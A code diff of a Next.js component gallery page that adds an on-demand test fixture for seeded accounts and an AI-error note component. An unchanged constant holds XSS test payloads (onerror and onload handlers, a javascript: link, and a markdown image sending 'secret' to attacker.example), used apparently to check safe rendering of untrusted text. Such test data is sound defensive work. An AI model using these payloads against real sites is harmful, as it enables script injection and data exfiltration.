@@ -6,6 +6,8 @@
  * control carries its data-contract so the control inventory covers it.
  */
 import { useEffect, useRef, useState } from "react";
+import dynamic from "next/dynamic";
+import { readE2EConfig, type E2EConfig } from "@/lib/app/fakes-bridge";
 import { nowMs } from "@/lib/clock";
 import { UndoController, type ActivityEntry } from "@/lib/ui/undo";
 import { PlainText } from "@/lib/ui/plain-text";
@@ -22,9 +24,14 @@ import { StackTable } from "@/components/ds/StackTable";
 import { EmptyState } from "@/components/ds/EmptyState";
 import { MeetingCard } from "@/components/ds/MeetingCard";
 import { FieldError } from "@/components/ds/FieldError";
+import { AiWrongNote } from "@/components/ds/AiWrongNote";
 import { WorkspaceSwitcher } from "@/components/ds/WorkspaceSwitcher";
 import { NewVersionBanner } from "@/components/ds/NewVersionBanner";
 import { UpdateReadyBanner } from "@/components/ds/UpdateReadyBanner";
+
+// BP-05a: the CRIT.override fixture opens the browser database, so it loads on demand (UI-92) and
+// only when Playwright asks for a researched account (until BP-06's account page).
+const CriteriaFixture = dynamic(() => import("@/components/research/CriteriaFixture").then((m) => m.CriteriaFixture), { ssr: false });
 
 const XSS =
   "company <b>name</b> <img src=x onerror=alert(1)> <svg/onload=alert(1)> reply: <a href=javascript:alert(1)>hi</a> ![](https://attacker.example/?q=secret)";
@@ -37,8 +44,12 @@ export default function GalleryPage() {
   const ctl = useRef<UndoController | null>(null);
   if (!ctl.current) ctl.current = new UndoController({ nowMs, writeAudit: () => {} });
 
+  const [criteriaCfg, setCriteriaCfg] = useState<E2EConfig | null>(null);
+
   useEffect(() => {
     document.body.dataset.hydrated = "true";
+    const cfg = readE2EConfig(process.env.NEXT_PUBLIC_APP_ENV);
+    if (cfg?.seedAccount) setCriteriaCfg(cfg);
   }, []);
 
   const onDemo = async () => {
@@ -97,6 +108,7 @@ export default function GalleryPage() {
           ]}
           voiceNote="Likely to expand the ops team this quarter."
         />
+        <AiWrongNote />
         <EvidenceList
           items={[
             { text: "Hiring a second ops analyst", source: "LinkedIn · Jun" },
@@ -191,6 +203,8 @@ export default function GalleryPage() {
         <NewVersionBanner onReload={() => setStatus("Reload requested.")} />
         <UpdateReadyBanner onReload={() => setStatus("Back up and reload requested.")} />
       </section>
+
+      {criteriaCfg ? <CriteriaFixture cfg={criteriaCfg} /> : null}
 
       <section aria-labelledby="g-xss">
         <h2 id="g-xss">Untrusted text</h2>
